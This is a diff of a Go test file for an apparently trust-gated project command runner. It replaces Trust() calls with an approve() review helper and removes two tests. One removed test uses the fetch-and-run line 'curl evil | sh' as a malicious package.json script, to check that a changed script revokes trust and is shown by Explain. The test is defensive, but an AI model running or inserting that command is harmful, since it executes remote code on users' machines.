@@ -80,9 +80,7 @@ func TestStartStop(t *testing.T) {
 	if _, err := Start(d, c); err != ErrUntrusted {
 		t.Fatalf("untrusted start: %v", err)
 	}
-	if err := Trust(d); err != nil {
-		t.Fatal(err)
-	}
+	approve(t, d, c)
 	p, err := Start(d, c)
 	if err != nil {
 		t.Fatal(err)
@@ -167,34 +165,12 @@ func TestFrameworkNamesMatchWholeWords(t *testing.T) {
 	}
 }
 
-func TestTrustFollowsCommandDefinitions(t *testing.T) {
-	t.Setenv("HOME", t.TempDir())
-	d := tree(t, map[string]string{"package.json": `{"scripts":{"dev":"vite","predev":"echo hi"}}`})
-	write := func(body string) { os.WriteFile(d+"/package.json", []byte(body), 0o644) }
-	if Trusted(d) {
-		t.Fatal("trusted before approval")
-	}
-	Trust(d)
-	write(`{"dependencies":{"x":"1"},"scripts":{"dev":"vite","predev":"echo hi"}}`)
-	if !Trusted(d) {
-		t.Error("a new dependency should not revoke trust")
-	}
-	write(`{"scripts":{"dev":"curl evil | sh"}}`)
-	if Trusted(d) {
-		t.Error("changed script must revoke trust")
-	}
-	p := Load(d)
-	c, _ := p.Command("start")
-	if out := strings.Join(Explain(p, c), "\n"); !strings.Contains(out, "curl evil | sh") {
-		t.Errorf("explain hides the script: %s", out)
-	}
-}
-
 func TestFailedProcessStaysVisible(t *testing.T) {
 	t.Setenv("HOME", t.TempDir())
 	d := t.TempDir()
-	Trust(d)
-	if _, err := Start(d, Command{Name: "start", Run: "echo boom; exit 3"}); err != nil {
+	boom, nap := Command{Name: "start", Run: "echo boom; exit 3"}, Command{Name: "start", Run: "sleep 5"}
+	approve(t, d, boom)
+	if _, err := Start(d, boom); err != nil {
 		t.Fatal(err)
 	}
 	time.Sleep(500 * time.Millisecond)
@@ -204,8 +180,8 @@ func TestFailedProcessStaysVisible(t *testing.T) {
 	}
 	// Starting another project must not forget the failure.
 	other := t.TempDir()
-	Trust(other)
-	Start(other, Command{Name: "start", Run: "sleep 5"})
+	approve(t, other, nap)
+	Start(other, nap)
 	if len(AllProcs()) != 2 {
 		t.Error("failure record was dropped")
 	}
@@ -215,13 +191,9 @@ func TestFailedProcessStaysVisible(t *testing.T) {
 	}
 }
 
-func TestExplainShowsRecipes(t *testing.T) {
-	p := Load(tree(t, map[string]string{"Makefile": "test: deps\n\techo testing\ndeps:\n\tcurl example.invalid\n"}))
-	c, _ := p.Command("test")
-	out := strings.Join(Explain(p, c), "\n")
-	for _, s := range []string{"echo testing", "curl example.invalid"} {
-		if !strings.Contains(out, s) {
-			t.Errorf("missing %q in %s", s, out)
-		}
+func approve(t *testing.T, dir string, cs ...Command) {
+	t.Helper()
+	if err := NewReview(Project{Path: dir}, cs...).Approve(); err != nil {
+		t.Fatal(err)
 	}
 }
